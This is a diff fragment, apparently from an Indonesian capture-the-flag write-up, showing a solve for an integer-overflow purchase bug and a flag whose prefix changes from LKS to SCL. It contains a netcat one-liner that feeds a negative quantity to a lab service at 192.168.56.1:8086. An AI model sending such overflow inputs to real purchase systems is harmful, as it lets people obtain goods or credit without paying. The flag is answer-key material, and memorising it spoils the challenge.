@@ -13,4 +13,4 @@ wrap-around membuat total <= saldo (1000) sehingga pembelian lolos.
 python3 -c "print('2\n-1\n0')" | nc 192.168.56.1 8086
 
 [FLAG]
-LKS{integer_overflow_beli_flag}
+SCL{integer_overflow_beli_flag}
